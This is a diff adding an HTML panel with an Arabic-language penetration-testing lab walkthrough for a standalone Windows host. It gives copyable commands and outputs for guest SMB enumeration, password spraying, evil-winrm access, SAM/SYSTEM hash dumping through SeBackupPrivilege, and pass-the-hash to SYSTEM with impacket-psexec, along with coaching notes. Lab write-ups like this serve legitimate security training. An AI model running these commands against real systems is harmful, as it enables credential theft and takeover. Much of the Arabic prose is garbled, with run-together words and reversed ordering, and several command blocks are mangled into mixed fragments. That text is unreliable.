@@ -1,0 +1,112 @@
+<article class="lab-panel" id="labs-lab01">
+<h2 class="lab-panel-title" data-i18n="labs.lab01_title" data-i18n-html="1">lab01</h2>
+<div class="lab-body">
+<p>لابتفاعلي · 01 )SRV01 (Windows Standalone</p>
+<p>مسارالاختراقالكاملوتنبيهاتنقاطالتحسين</p>
+<h2>ملخصالمسار ) ( Attack Chain</h2>
+<p>) Nmap (135, 139, 445, 3389, 5985 جهازويندوزمستقلبدونويبوبدون DC 1</p>
+<p>) SMB Guest Share (IT-Backup قائمةمستخدمينوباسوورد svc_backup 2</p>
+<p>) nxc Spray (SMB + WinRM الحسابشغالعلى WinRM 3</p>
+<p>) evil-winrm (svc_backup دخولأوليعلىالجهاز 4</p>
+<p>) SeBackupPrivilege (Disabled موجودةفيالتوكنوتنتظرالتفعيل 5</p>
+<p>) nxc -M backup_operator (SAM + SYSTEM هاش Administrator المحلي 6</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>impacket-psexec PtH دخولبالهاشبدونكسره 7</code></pre></div>
+<p>NT AUTHORITY\SYSTEM قراءة proof.txt وإقفالالمشين 8</p>
+<h2>.1 قراءةالبورتاتوأولخطوة ) ( Recon</h2>
+<p>نتيجة nmap على 10.10.10.50</p>
+<div class="tablewrap"><table><thead><tr>
+<th>PORT</th>
+<th>STATE</th>
+<th>SERVICE</th>
+</tr></thead><tbody>
+<tr><td>135/tcp</td><td>open</td><td>msrpc</td></tr>
+<tr><td>139/tcp</td><td>open</td><td>netbios-ssn</td></tr>
+<tr><td>445/tcp</td><td>open</td><td>microsoft-ds</td></tr>
+<tr><td>3389/tcp</td><td>open</td><td>ms-wbt-server</td></tr>
+<tr><td>5985/tcp</td><td>open</td><td>wsman</td></tr>
+</tbody></table></div>
+<p>البورت 598 فيالسؤالاعتبرناه .( WinRM ) 5985 مافيه : 80 / 443 يعنيمافيهموقعويبنبدأمنه . مافيه : 88 / 389 يعنيالجهازمو ، DC هوجهازويندوزمستقل ) .( Standalone مامعناأيبياناتدخول،فأولبابمنطقيهو SMB بحساب . null / guest</p>
+<p>guest فحصالشيرزبحساب :الأمر</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc smb 10.10.10.50 -u &#x27;guest&#x27; -p &#x27;&#x27; --shares</code></pre></div>
+<p>: المخرجات</p>
+<pre class="lab-output"><code>SMB 10.10.10.50 445 SRV01 [+] SRV01\guest:
+SMB 10.10.10.50 445 SRV01 Share Permissions Remark
+SMB 10.10.10.50 445 SRV01 ----- ----------- ------
+SMB 10.10.10.50 445 SRV01 ADMIN$ Remote Admin
+SMB 10.10.10.50 445 SRV01 IPC$ READ Remote IPC
+SMB 10.10.10.50 445 SRV01 IT-Backup READ Internal backups</code></pre>
+<p>: ولقيناملفين smbclient فدخلناهبـ، ( READ ) مفتوحللقراءة IT-Backup شير</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>smbclient //10.10.10.50/IT-Backup -U guest%</code></pre></div>
+<p>: users.txt محتوى</p>
+<pre class="lab-output"><code>Administrator
+svc_backup
+sara
+omar</code></pre>
+<p>: notes.txt محتوى</p>
+<p>Reminder: rotated svc_backup password to Winter2026! Test remote management access after maintenance.</p>
+<p>. spray وقائمةمستخدمينجاهزةللـ svc_backup / Winter2026! صارمعنا</p>
+<p>) تنبيهمهم (نقطةتحسين</p>
+<p>.&quot; يمكنتكونشغالهبالخلفيهوبعطيهااوبشنماتسويهتعاليعشانماتخربالمشين Hydra &quot; : وشقلت وتتأكدإنهمافيه، SMB / RPC قبلمايكونمعكأسماءمستخدمينمن RDP على hydra لاتشّغل:التصحيح . والتخمينآخرًا،التعدادأولًا . وإلاتضيعوقتأوتقفلالحسابات .( lockout ) سياسةقفلحساب</p>
+<h2>( Initial Access ) فحصالصلاحياتوالدخولالأولي .2</h2>
+<p>SMB + WinRM على spray الـ</p>
+<p>: users.txt علىكلالمستخدمينفي Winter2026! نجّربالباسوورد :الأوامر</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc smb 10.10.10.50 -u users.txt -p &#x27;Winter2026!&#x27; --continue-on-success
+nxc winrm 10.10.10.50 -u users.txt -p &#x27;Winter2026!&#x27; --continue-on-success</code></pre></div>
+<p>: المخرجات</p>
+<pre class="lab-output"><code>SMB 10.10.10.50 445 SRV01 [+] SRV01\svc_backup:Winter2026!
+WINRM 10.10.10.50 5985 SRV01 [+] SRV01\svc_backup:Winter2026! (Pwn3d!)</code></pre>
+<p>. موأدمنمحلي svc_backup يعني: (Pwn3d!) الحسابصحيحلكنبدون SMB على . WinRM يعنيالحسابيقدريدخلبجلسة: (Pwn3d!) ظهر WinRM على</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>evil-winrm الدخولبـ</code></pre></div>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>evil-winrm -i 10.10.10.50 -u svc_backup -p &#x27;Winter2026!&#x27;</code></pre></div>
+<p>: المخرجات</p>
+<pre class="lab-output"><code>*Evil-WinRM* PS C:\Users\svc_backup\Documents&gt; whoami
+srv01\svc_backup</code></pre>
+<p>) تنبيهمهم (نقطةتحسين</p>
+<p>وفكرتتدخلعليه،&quot; بالغالببيكونلهوصولعلىذاالبروتوكول svc_backup &quot; لأن RDP اخترت: وشقلت . evil-winrm قبل ( ومو WinRM ) Remote Management Users ( غالبًاتكونضمن svc_* ) حساباتالخدمات:التصحيح أسرعوأخففيرفعالملفاتورفع evil-winrm وفوقكذا .( RDP ) Remote Desktop Users ضمن . كخيارأخير RDP وخّل WinRM ابدأبـ . الصلاحية</p>
+<p>( Privilege Escalation ) فحصالصلاحياتورفعالصلاحية .3 whoami /all نتيجة</p>
+<p>whoami /all</p>
+<p>: المخرجات</p>
+<p>User Name : srv01\svc_backup Groups : BUILTIN\Backup Operators BUILTIN\Remote Management Users</p>
+<p>Privilege Name State ============================= ======== SeBackupPrivilege Disabled SeRestorePrivilege Disabled SeShutdownPrivilege Disabled SeChangeNotifyPrivilege Enabled</p>
+<p>حتىلومكتوبجنبها SeBackupPrivilege وعنده، BUILTIN\Backup Operators الحسابضمن . Disabled</p>
+<p>backup_operator بـ SAM + SYSTEM سحب :الأمر</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc smb 10.10.10.50 -u svc_backup -p &#x27;Winter2026!&#x27; -M backup_operator</code></pre></div>
+<p>: المخرجات</p>
+<pre class="lab-output"><code>Administrator:500:aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c:::
+svc_backup:1004:aad3b435b51404eeaad3b435b51404ee:c2a1b4...:::</code></pre>
+<p>. 8846f7eaee8fb117ad06bdd830b7586c : المحلي Administrator صارمعناهاش</p>
+<p>1 ) تنبيهمهم (نقطةتحسين</p>
+<p>.&quot; بحاولاقراصلاحيهفولدر notify حق priv &quot;بماانعنديفقط: وشقلت مالها، صلاحيةافتراضيةعندكلمستخدمعاديفيويندوز SeChangeNotifyPrivilege :التصحيح . SeBackupPrivilege مثل Disabled ورّكزعلىالصلاحياتالليجنبها،لاتضيعوقتكعليها . استغلال</p>
+<p>تنبيهمهم (نقطةتحسين ) 2</p>
+<p>وشقلت &quot; :معرفبذيالحالههلتفيدولالازم Backup شغال؟&quot;. التصحيح :حالة Disabled بجانب SeBackupPrivilege ماتعنيإنالصلاحيةمعّطلةأوممنوعة . تعنيإنها موجودةفيالتوكنوتنتظرالأداةتفّعلها،مثل reg save و robocopy /b و . nxc -M backup_operator وماتحتاجخدمة Backup تكونشغالة .</p>
+<p>تنبيهمهم (نقطةتحسين ) 3</p>
+<p>الفرقبينجهازمستقلو DC قبل : diskshadow لأنالبورتاتمافيها ، 88 / 389 فالجهازمستقلوماعليه ntds.dit أصلًا . لذلكنسحب SAM + SYSTEM فقط،ومانروحلخطوات . diskshadow هذاموبسبب ، Disabled السببهونوعالجهاز .</p>
+<h2>.4 الدخولكـ ( Pass the Hash ) SYSTEM</h2>
+<p>عبر impacket-psexec الدخولبالهاش</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>impacket-psexec -hashes :8846f7eaee8fb117ad06bdd830b7586c Administrator@10.10.10.50</code></pre></div>
+<pre class="lab-output"><code>C:\Windows\system32&gt; whoami
+nt authority\system
+C:\Windows\system32&gt; type C:\Users\Administrator\Desktop\proof.txt
+7f9c2b8a4e1d6035a9c8e7b2d1f406a3</code></pre>
+<p>قّفلناالمشين SRV01 بنظافة guest SMB :ثم WinRM ثم SeBackupPrivilege ثم PtH ثم . SYSTEM</p>
+<p>تنبيهمهم (نقطةتحسين )</p>
+<p>الخيارالليقّيمته :الدخولبـ RDP بالهاش ،وقلت &quot;بالغالبمابدخل&quot; وهذاصحيح .</p>
+<h2>القاعدة Pass the Hash :مع ( xfreerdp /pth:$hash ) RDP يرفضافتراضيًاإلالوكانتميزة</h2>
+<p>Restricted Admin Mode مفّعلة ) .( DisableRestrictedAdmin = 0 فدايمابدأبـ</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>evil-winrm -H أو . impacket-psexec -hashes :$hash</code></pre></div>
+<p>(مرجعسريعقبلالاختبار) ملخصنقاطالانتباهوالتحسين التصحيح / القاعدةالذهبية الموقف / وشقلتأوفكرتفيه</p>
+<pre class="lab-output"><code>SMB / RPC</code></pre>
+<p>لاتشّغل hydra قبلماتجيبأسماءمستخدمينمن تشغيل hydra على RDP بالخلفيةمنأولخطوة وتتأكدمافيه lockout</p>
+<p>حسابات *_ svc غالبًافي Remote Management Users مو svc_backup تجربة RDP قبل evil-winrm لأن ، Remote Desktop Users و evil-winrm أسرع &quot;بالغالبلهوصول&quot;</p>
+<p>صلاحيةافتراضيةعندكلمستخدم،مالهااستغلال،تجاهلها التركيزعلى SeChangeNotifyPrivilege لأنهاالوحيدة</p>
+<p><code>Enabled</code></p>
+<p>Disabled تعنيموجودةوتنتظرالأداةتفّعلها، reg save : عدمالتأكدهل SeBackupPrivilege تفيدوهي</p>
+<div class="cmd"><button class="copy" data-i18n="ui.copy">Copy</button><pre><code>nxc -M backup_operator ، robocopy /b Disabled أولازم Backup شغال</code></pre></div>
+<p>88 / 389 الجهازمستقل،اسحب SAM + شوفالبورتاتأولًا :بدون التفكيرفي diskshadow و ntds.dit علىأيجهاز SYSTEM فقط فيه SeBackupPrivilege</p>
+<p>، Restricted Admin Mode ابدأبـ evil- يرفضافتراضيًابدون الدخولبالهاشعبر ( xfreerdp /pth:$hash ) RDP winrm -H أو impacket-psexec -hashes :$hash</p>
+<p>نقاطقوةممتازةظهرتعندك</p>
+<p>SMB أولًا،وهذاأصحباببدونبياناتدخول . بدأتبـ null / guest</p>
+<p>سويتالـ spray قبلماتتعّمقفيأيبروتوكول . استبعدت psexec لأن SMB مارّجع )! ، (Pwn3d يعنيالحسابموأدمنمحلي . عرفتإن GodPotato يحتاج ، SeImpersonatePrivilege وهيموموجودةهنا . استبعدتكسرالهاشو Golden Ticket هنا،لأنالهاشُيستخدممباشرةوالمشينمستقلةبدون . DC</p>
+</div>
+<p class="lab-pdf-dl"><a href="labs/lab01-srv01-walkthrough-darkmode.pdf" download>Download original PDF</a></p>
+</article>
